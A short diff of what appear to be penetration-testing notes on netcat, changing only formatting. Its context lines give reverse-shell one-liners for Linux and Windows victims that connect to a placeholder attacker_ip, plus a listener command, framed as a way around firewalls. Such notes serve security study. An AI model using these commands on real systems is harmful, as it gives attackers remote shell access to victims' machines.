@@ -20,7 +20,7 @@ root@kali:~# nc -h
 ### Create reverse shell using nc.exe (Easier to bypass firewall)
 * **-e /bin/bash for Linux victim and -e cmd.exe for Windows victim**
 * Victim can ping attacker
-* Attacker to listen: nc -nlvp 4444
+* Attacker to listen: **`nc -nlvp 4444`**
 * Linux victim to execute reverse shell: **`nc -nv attacker_ip 4444 -e /bin/bash`**
 * Windows victim to execute reverse shell: **`nc.exe -nv attacker_ip 4444 -e cmd.exe`**
 
